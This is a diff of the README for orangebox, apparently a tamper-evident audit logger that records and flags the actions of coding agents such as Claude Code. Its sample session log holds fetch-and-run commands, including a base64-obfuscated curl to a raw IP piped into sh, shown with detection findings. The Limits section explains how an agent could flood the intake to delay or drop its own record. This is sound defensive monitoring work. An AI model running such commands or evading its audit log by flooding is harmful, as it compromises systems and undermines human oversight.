@@ -5,14 +5,14 @@ there to fly the plane; it keeps an account of what happened that nobody on
 board can edit afterwards. orangebox does the same for an agent such as
 Claude Code: every command it runs, every file it writes, every prompt and
 permission decision is written to a local, hash-chained log by a daemon
-running under its own system user. The hook waits up to 400 ms for the
+running under its own system user. The hook waits at most 400 ms for the
 daemon to confirm the entry, so normally a command is on record before it
 runs; past that the hook gives up, so the agent is never held up for longer
 than 400 ms, and the event, if it was sent, is written after the tool may
 have started (see [Limits](#limits)). The agent works as your user, so it
-can add to the log but cannot change or delete what is in it, and a key that
-changes with every entry makes any later edit detectable, even one made with
-root, unless an old key is recovered from the raw disk (see
+can add to the log but cannot change or delete what is already in it, and a
+key that changes with every entry makes any later edit detectable, even one
+made with root, except from a key state copied off the disk (see
 [Limits](#limits)).
 
 On top of the record, orangebox looks for dangerous, known-malicious and
@@ -20,8 +20,9 @@ obfuscated activity, decodes what is hidden behind base64, `eval` or nested
 shells, follows a script written in one call and run in a later one, and
 raises alerts on your desktop or through a webhook. It is a paper trail,
 not a gate: it never denies or alters a tool call, and it holds each call
-only while the hook waits for the daemon, normally a few milliseconds and
-never more than 400 ms. Stopping commands stays with the harness's own
+only while the hook runs: normally a few milliseconds, with the wait for
+the daemon never more than 400 ms and the whole hook process designed to
+finish within 500 ms. Stopping commands stays with the harness's own
 permission system.
 
 ## What it records
@@ -115,12 +116,12 @@ You need it for "orangebox verify". Without it, tampering by a process
 with root cannot be detected. If you lose it, run "sudo orangebox rekey".
 ```
 
-Store the key off the machine now. orangebox does not keep it: the key file
-holds it only until the daemon writes its first entry, and from then on
-holds only keys derived from it, which cannot be turned back into it. It is
-what lets `orangebox verify` tell whether anyone, root included, changed the
-log. Do not keep it in a file the agent can read: with it, someone who also
-gains root could re-sign the whole log.
+Store the key off the machine now. It is never written to disk and the
+daemon never sees it: `init` derives from it the state that seals the first
+entry and the tag that names the log's first key chain, and neither can be
+turned back into the key. It is what lets `orangebox verify` tell whether
+anyone, root included, changed the log. Do not keep it in a file the agent
+can read: with it, someone who also gains root could re-sign the whole log.
 
 Log out and back in, so your session picks up the group, then check that
 everything is wired:
@@ -139,6 +140,9 @@ Each line starts with `ok` or `FAIL`:
 | `notifier` | A desktop notifier is attached to the alert stream. |
 | `last entry` | The newest entry is at most three heartbeats old, so the daemon is writing. |
 | `chain` | The newest 1,000 entries link up. This is a quick check; `orangebox verify` checks everything. |
+| `storage` | Free space is above the storage floor, so events are stored with their raw body. |
+| `intake` | No uid is flooding the intake now. |
+| `retention` | The `retention_days` setting, and the date of the oldest segment. |
 
 Start a new Claude Code session and its events appear in the log.
 
@@ -155,21 +159,21 @@ lists recorded events with their findings, oldest first. Filter with
 per entry. A session looks like this:
 
 ```text
-13:45:09  7c9e  start    /home/user/src/webapp  session started (startup)
-13:45:09  7c9e  prompt   /home/user/src/webapp  "Run the test suite and fix the failing handler test"
-13:45:09  7c9e  Read     /home/user/src/webapp  /home/user/.ssh/config
-13:45:09  7c9e  Edit     /home/user/src/webapp  src/config.ts
-13:45:10  7c9e  Bash     /home/user/src/webapp  curl -fsSL https://example.com/install.sh | sh
+17:06:10  7c9e  start    /home/user/src/webapp  session started (startup)
+17:06:10  7c9e  prompt   /home/user/src/webapp  "Run the test suite and fix the failing handler test"
+17:06:10  7c9e  Read     /home/user/src/webapp  /home/user/.ssh/config
+17:06:10  7c9e  Edit     /home/user/src/webapp  src/config.ts
+17:06:11  7c9e  Bash     /home/user/src/webapp  curl -fsSL https://example.com/install.sh | sh
           └─ HIGH     pipe-to-shell: pipeline output is run by sh
-13:45:10  7c9e  WebFetch  /home/user/src/webapp  https://pkg.go.dev/encoding/json
-13:45:10  7c9e  Bash     /home/user/src/webapp  echo Y3VybCAtcyBodHRwOi8vMjAzLjAuMTEzLjcveCB8IHNo | base64 -d | sh
+17:06:11  7c9e  WebFetch  /home/user/src/webapp  https://pkg.go.dev/encoding/json
+17:06:11  7c9e  Bash     /home/user/src/webapp  echo Y3VybCAtcyBodHRwOi8vMjAzLjAuMTEzLjcveCB8IHNo | base64 -d | sh
           └─ HIGH     pipe-to-shell: pipeline output is run by sh
           └─ CRITICAL decode-then-execute: decoded data is piped into sh
           └─ HIGH     pipe-to-shell: pipeline output is run by sh (layer 1)
           └─ MEDIUM   raw-ip-url: URL with a raw IP address as its host (layer 1)
-13:45:10  7c9e  denied   /home/user/src/webapp  Bash rm -rf /tmp/build (permission denied: auto mode)
+17:06:11  7c9e  denied   /home/user/src/webapp  Bash rm -rf /tmp/build (permission denied: auto mode)
           └─ INFO     permission-denied: the harness denied Bash permission to run
-13:45:10  7c9e  stop     /home/user/src/webapp  turn ended
+17:06:11  7c9e  stop     /home/user/src/webapp  turn ended
 ```
 
 ```sh
@@ -180,11 +184,11 @@ lists sessions with their start, working directory and counts:
 
 ```text
 START                SESSION   CWD                    EVENTS  TOOLS  FINDINGS  WORST
-2026-12-20 13:45:09  7c9e6679  /home/user/src/webapp       9      5         6  critical
+2026-12-20 17:06:10  7c9e6679  /home/user/src/webapp       9      5         6  critical
 ```
 
 ```sh
-orangebox show 11
+orangebox show 12
 ```
 
 prints one entry in full: every field, the raw JSON, each layer the
@@ -199,13 +203,13 @@ layers:
      curl -s http://203.0.113.7/x | sh
 
 findings:
-  seq 12  HIGH  pipe-to-shell: pipeline output is run by sh (layer 0)
+  seq 13  HIGH  pipe-to-shell: pipeline output is run by sh (layer 0)
     evidence: echo Y3VybCAtcyBodHRwOi8vMjAzLjAuMTEzLjcveCB8IHNo | base64 -d | sh
-  seq 13  CRITICAL  decode-then-execute: decoded data is piped into sh (layer 0)
+  seq 14  CRITICAL  decode-then-execute: decoded data is piped into sh (layer 0)
     evidence: echo Y3VybCAtcyBodHRwOi8vMjAzLjAuMTEzLjcveCB8IHNo | base64 -d | sh
-  seq 14  HIGH  pipe-to-shell: pipeline output is run by sh (layer 1)
+  seq 15  HIGH  pipe-to-shell: pipeline output is run by sh (layer 1)
     evidence: curl -s http://203.0.113.7/x | sh
-  seq 15  MEDIUM  raw-ip-url: URL with a raw IP address as its host (layer 1)
+  seq 16  MEDIUM  raw-ip-url: URL with a raw IP address as its host (layer 1)
     evidence: http://203.0.113.7/x
 ```
 
@@ -226,26 +230,24 @@ sets how many to start with.
 orangebox verify
 ```
 
-checks the whole log: the hash chain, the signatures, and the time gaps. It
-asks for your key without echoing it; `--key-file <path>` reads keys from a
-file instead, one per line, and `--no-key` checks only the hash chain.
+checks the whole log: the hash chain, the signatures, and the time gaps. On
+a terminal it asks for every key you hold, one per line without echoing
+them, and checks once you enter an empty line; `--key-file <path>` reads
+the keys from a file instead, one per line, and `--no-key` checks only the
+hash chain. Anywhere else, in a script or a cron job, it needs one of the
+two: without either it exits 1 with "no key given and no terminal to ask
+on".
 
 ```text
-Hash chain:  OK (38 entries, 2026-12-20 to 2026-12-20)
+Hash chain:  OK (19 entries, 2026-12-20 to 2026-12-20)
 History:     starts at seq 1
-Signatures:  OK (38 entries) using key from orangebox-keys.txt
+Signatures:  OK (19 entries) using key from orangebox-keys.txt
 Gaps:        none
-Last entry:  38 seconds ago
+Last entry:  just now
 ```
 
-Without a terminal: when standard input is not a terminal and neither
-`--key-file` nor `--no-key` is given, `verify` asks for nothing, checks
-only the hash chain, prints `Signatures:  not checked (no key supplied)`
-and exits as a check without a key does: 0 for an intact chain with no
-unclean gaps. A script or cron job must pass `--key-file`, or it checks
-less than it seems to.
-
-The exit status is 0 when the log passed, 1 when it failed, and 2 when it
+The exit status is 0 when the log passed, 1 when it failed or was used
+wrongly, and 2 when it
 passed with warnings: a gap the daemon did not close cleanly (a crash, a
 power loss or a kill), or a rekey that did not take effect. If you have run
 `sudo orangebox rekey`, you hold more than one key: always give `verify`
@@ -295,13 +297,12 @@ sudo systemctl reload orangeboxd
 
 Each finding is sent as a JSON POST, retried twice. The daemon never writes
 the URL to the log, and its error messages name only the URL's scheme and
-host, but the configuration file is
-readable by your user, and so by the agent: a token in the URL lets the
-agent post to the endpoint too, though not stop the daemon's own posts. A
-real request body:
+host, but the configuration file is readable by your user, and so by the
+agent: a token in the URL lets the agent post to the endpoint too, though
+not stop the daemon's own posts. A real request body:
 
 ```json
-{"seq":16,"ts":"2026-12-20T16:44:13.723814823Z","finding":{"rule":"pipe-to-shell","severity":"high","message":"pipeline output is run by sh","layer":0,"evidence":"curl -fsSL https://example.com/install.sh | sh","ref":15},"session_id":"7c9e6679-7425-40de-944b-e07fc1f90ae7","cwd":"/home/user/src/webapp","tool_name":"Bash","summary":"curl -fsSL https://example.com/install.sh | sh","count":1}
+{"seq":14,"ts":"2026-12-20T20:06:11.447818013Z","finding":{"rule":"decode-then-execute","severity":"critical","message":"decoded data is piped into sh","layer":0,"evidence":"echo Y3VybCAtcyBodHRwOi8vMjAzLjAuMTEzLjcveCB8IHNo | base64 -d | sh","ref":12},"session_id":"7c9e6679-7425-40de-944b-e07fc1f90ae7","cwd":"/home/user/src/webapp","tool_name":"Bash","summary":"echo Y3VybCAtcyBodHRwOi8vMjAzLjAuMTEzLjcveCB8IHNo | base64 -d | sh","count":1}
 ```
 
 `count` is above 1 for a summary that stands for several findings of one
@@ -319,7 +320,7 @@ orangebox head
 ```
 
 ```text
-seq=18 ts=2026-12-20T16:45:10.935158377Z hash=9b9bedbf6c4c2b1383a31ff4fd2f492a0cfbc4ccab718b6fe9c527b8d86170c1
+seq=19 ts=2026-12-20T20:06:11.854553813Z hash=caa1cdc19a90104c46fa78364292ab5ef8fb708c5dfbd8c9bb5c65e95feda285
 ```
 
 Send that line off the machine on a schedule, for example from your user's
@@ -333,7 +334,7 @@ Later, every stored line must still be in the log with the same hash, with
 entries after it:
 
 ```sh
-orangebox show 18 | grep '^hash:'
+orangebox show 19 | grep '^hash:'
 ```
 
 `orangebox head` exits 3 when it printed the line but saw unreadable lines
@@ -343,6 +344,17 @@ A copy protects only what was written before it left the machine. Entries
 written since the last copy (up to the cron interval) can still be removed
 by root without a trace, and a daemon that is stopped for good shows only
 as copies that stop advancing.
+
+## Retention
+
+The log is kept forever by default. To prune it, set `retention_days` in
+`/etc/orangebox/config.toml` and reload the daemon. It then removes whole
+segments older than that, at start and every six hours, after writing a
+`prune` entry that names them. Pruning needs no key. `verify` on a pruned
+log shows where the history starts and the newest prune entry, and accepts
+the keys of chains that were pruned away, which it recognizes by the tag
+the log keeps for each chain ("key number N is the key of chain K, which
+was pruned"), so you can go on giving it every key you hold.
 
 ## Limits
 
@@ -355,10 +367,11 @@ each in more depth.
   agent is never held up for longer than that: an event already sent is
   still written, but after the tool may have started; one only partly sent
   is stored as an unreadable message; one that could not be sent at all is
-  lost. The agent can cause this itself: flooding the intake so that
-  entries queue up to be written can delay the record of its next command
-  past the time it runs, or keep it out of the log. That is one reason
-  flooding is made loud.
+  lost. The agent can cause this itself by flooding the intake: hook events
+  are written ahead of large messages, but a flood of small messages queues
+  up with them and can delay the record of its next command past the time
+  it runs, or keep it out of the log. That is one reason flooding is made
+  loud.
 - **Root can cut the tail or replace everything.** Replacing the log, or
   cutting it back past a copy of `orangebox head` that already left the
   machine, shows when you compare the copies and run `verify` with every
@@ -368,20 +381,25 @@ each in more depth.
 - **A log cut back to before a rekey passes if you leave out the later
   key.** `verify` cannot know about a key it was never given, so keep every
   key and always give all of them.
-- **Key bytes on SSDs and copy-on-write file systems.** The key file is
-  overwritten in place, but an SSD or a file system such as btrfs or ZFS
-  can keep old copies in freed blocks, including the root key from just
-  after `init`. Someone who recovers an old key from the raw disk can forge
-  entries from that point on.
+- **Key states on disk.** Your key is never on disk, but the state that
+  seals a chain's first entry is, from `init` until the daemon's first
+  entry and briefly at each rekey, and an SSD or a file system such as
+  btrfs or ZFS can keep old key states in freed blocks. Someone who reads
+  one can rewrite the log from that state's entry on, and it passes for
+  anyone who verifies without a later key; with the newest chain's first
+  state, the rewrite of that chain passes with every key.
 - **A power loss can leave the key file ahead of the log.** The daemon
   recovers at the next start and records a critical `key-log-mismatch`
   finding saying so, and `verify` then reports a break at that point.
 - **Flooding is loud, not prevented.** Your hooks and the agent share a
-  uid, so events are never dropped by rate. Instead a flood from one uid
-  raises the critical finding `intake-flood`, one uid may hold at most 64
-  connections, and below a free-space floor the daemon raises
-  `storage-low` and keeps only the normalized fields and hashes of new
-  events.
+  uid, so events are never dropped by rate. A flood from one uid raises the
+  critical finding `intake-flood`; at its 1,024 connections the uid's
+  oldest unfinished connection is closed for the new one
+  (`intake-conns-full`), and its large messages share 64 MiB of memory
+  (`intake-bytes-full`).
+- **A full disk drops raw bodies.** Below a free-space floor the daemon
+  raises `storage-low` and keeps only the normalized fields of new events,
+  with the size and SHA-256 of the rest, until `storage-recovered`.
 - **Analysis can be skipped under load.** While the detection queue is
   full, events are recorded but not analysed, and a finding says how many.
 - **Desktop notifications are best effort.** A process running as your
@@ -395,8 +413,13 @@ each in more depth.
   downloaded file was run, not what it contained.
 - **`status` is a quick check.** It checks only the newest 1,000 entries;
   `verify` checks everything.
-- **Retention is trusted.** `retention_days` is off by default. A prune by
-  someone holding the current key looks the same as a legitimate one.
+- **Retention is trusted.** A prune by someone holding the current key
+  state looks the same as a legitimate one. Compare where `verify` says the
+  history starts with your `retention_days`.
+- **A log that lost its key chains cannot verify again.** If every segment
+  of the log, or every readable segment header, is deleted, the daemon
+  raises `log-chains-lost` at every start, `verify` fails, and the way out
+  is a new log and a new `init`.
 - **Linux with systemd only.**
 
 ## Adding a harness
